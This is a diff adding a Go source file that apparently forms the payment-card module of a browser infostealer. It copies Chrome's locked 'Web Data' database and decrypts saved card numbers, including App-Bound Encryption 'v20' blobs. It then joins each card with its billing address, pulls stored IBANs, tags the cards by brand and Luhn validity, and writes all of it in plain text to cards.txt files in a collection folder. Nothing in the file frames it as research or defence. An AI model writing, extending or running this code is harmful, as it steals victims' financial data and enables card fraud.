@@ -1,0 +1,189 @@
+﻿package main
+
+import (
+	"database/sql"
+	"encoding/binary"
+	"fmt"
+	"os"
+	"path/filepath"
+	"strings"
+)
+
+func luhnOK2(s string) bool {
+	if len(s) < 13 || len(s) > 19 {
+		return false
+	}
+	sum, alt := 0, false
+	for i := len(s) - 1; i >= 0; i-- {
+		c := s[i]
+		if c < '0' || c > '9' {
+			return false
+		}
+		d := int(c - '0')
+		if alt {
+			d *= 2
+			if d > 9 {
+				d -= 9
+			}
+		}
+		sum += d
+		alt = !alt
+	}
+	return sum%10 == 0
+}
+
+func cardBrand2(n string) string {
+	switch {
+	case strings.HasPrefix(n, "4"):
+		return "visa"
+	case len(n) >= 2 && n[:2] >= "51" && n[:2] <= "55":
+		return "mastercard"
+	case len(n) >= 4 && n[:4] >= "2221" && n[:4] <= "2720":
+		return "mastercard"
+	case len(n) >= 2 && (n[:2] == "34" || n[:2] == "37"):
+		return "amex"
+	case len(n) >= 4 && n[:4] == "6011":
+		return "discover"
+	case len(n) >= 4 && n[:4] == "3528":
+		return "jcb"
+	case len(n) >= 3 && (n[:3] == "300" || n[:3] == "305" || n[:2] == "36" || n[:2] == "38"):
+		return "diners"
+	default:
+		return "card"
+	}
+}
+
+func abeValue(blob []byte) []byte {
+	if len(blob) > 4 && string(blob[:3]) == "v20" {
+		rest := blob[4:]
+		if m := abeMaster(rest); len(m) > 0 {
+			return m
+		}
+		if len(rest) == 93 {
+			env := make([]byte, 8+len(rest))
+			binary.LittleEndian.PutUint32(env[4:], uint32(len(rest)))
+			copy(env[8:], rest)
+			if m := abeMaster(env); len(m) > 0 {
+				return m
+			}
+		}
+	}
+	return nil
+}
+func openDBRO(p string) *sql.DB {
+    q := "file:///" + strings.ReplaceAll(p, "\x5c", "/") + "?mode=ro&_pragma=busy_timeout(4000)"
+    db, err := sql.Open("sqlite", q)
+    if err != nil { return nil }
+    if err := db.Ping(); err != nil { db.Close(); return nil }
+    return db
+}
+
+func openWebData(live, cp string) (*sql.DB, func()) {
+    if db := openDBRO(live); db != nil {
+        return db, func() { db.Close() }
+    }
+    tmp, err := os.MkdirTemp("", "wd")
+    if err != nil {
+        if db := openDB(cp); db != nil { return db, func() { db.Close() } }
+        return nil, func() {}
+    }
+    for _, s := range []string{"", "-wal", "-shm"} {
+        _, _ = copyTo(live+s, filepath.Join(tmp, "Web Data"+s))
+    }
+    db := openDB(filepath.Join(tmp, "Web Data"))
+    if db != nil {
+        db.Exec("PRAGMA journal_mode=WAL")
+        db.Exec("PRAGMA wal_checkpoint(TRUNCATE)")
+    }
+    return db, func() { if db != nil { db.Close() }; os.RemoveAll(tmp) }
+}
+
+func dumpCards2(key []byte, live, dbPath, dst string) {
+    db, done := openWebData(live, dbPath)
+    defer done()
+    if db == nil {
+        return
+    }
+    logf("carddb %s", live)
+	var out strings.Builder
+	n := 0
+	rows, err := db.Query("SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted, IFNULL(billing_address_id, '') FROM credit_cards")
+	if err != nil {
+		logf("cardq err %v", err)
+	}
+	if err == nil {
+		for rows.Next() {
+			var nm, em, ey sql.NullString
+			var blob []byte
+			var addrID string
+			if rows.Scan(&nm, &em, &ey, &blob, &addrID) != nil {
+				continue
+			}
+			if len(blob) > 6 {
+				logf("cardblob len=%d head=%x", len(blob), blob[:6])
+			}
+			num := ""
+			if len(blob) > 3 && string(blob[:3]) == "v20" {
+				for _, off := range []int{3, 4} {
+					if len(blob) > off {
+						if m := abeValue(blob); len(m) > 0 {
+							num = strings.ReplaceAll(strings.TrimSpace(string(m)), " ", "")
+							break
+						}
+					}
+				}
+			}
+			if len(blob) > 0 {
+				s, ok := decryptBlob(key, blob)
+				if !ok {
+					if m := abeMaster(blob); len(m) > 0 {
+						s, ok = string(m), true
+					}
+				}
+				if ok {
+					num = strings.ReplaceAll(strings.TrimSpace(s), " ", "")
+				}
+			}
+			if num == "" {
+				continue
+			}
+			addr := ""
+			if addrID != "" {
+				var a1, a2, a3, a4, a5 sql.NullString
+				if db.QueryRow("SELECT IFNULL(company_name,''),IFNULL(street_address,''),IFNULL(city_name,''),IFNULL(zip_code,''),IFNULL(country_name,'') FROM addresses WHERE id=?", addrID).Scan(&a5, &a1, &a2, &a3, &a4) == nil {
+					addr = strings.Trim(strings.Join([]string{a5.String, a1.String, a2.String, a3.String, a4.String}, ", "), ", ")
+				}
+			}
+			tag := ""
+			if !luhnOK2(num) {
+				tag = " (no-luhn)"
+			}
+			n++
+			out.WriteString(fmt.Sprintf("%s | %s | %s/%s | %s | addr: %s | cvv: -%s\n", cardBrand2(num), num, em.String, ey.String, nm.String, addr, tag))
+		}
+		rows.Close()
+	}
+	if ib, e := db.Query("SELECT iban, nickname FROM local_ibans"); e == nil {
+		for ib.Next() {
+			var v, nk sql.NullString
+			if ib.Scan(&v, &nk) != nil || v.String == "" {
+				continue
+			}
+			out.WriteString("iban | " + v.String + " | " + nk.String + "\n")
+			n++
+		}
+		ib.Close()
+	}
+	logf("cards2 n=%d", n)
+	if n == 0 {
+		return
+	}
+	for _, p := range []string{filepath.Join(dst, "cards.txt"), filepath.Join(dst, "banks", "cards.txt")} {
+		os.MkdirAll(filepath.Dir(p), 0o755)
+		if f, e := os.OpenFile(p, os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0o644); e == nil {
+			f.WriteString(out.String())
+			f.Close()
+		}
+	}
+	logf("cards2 %d", n)
+}
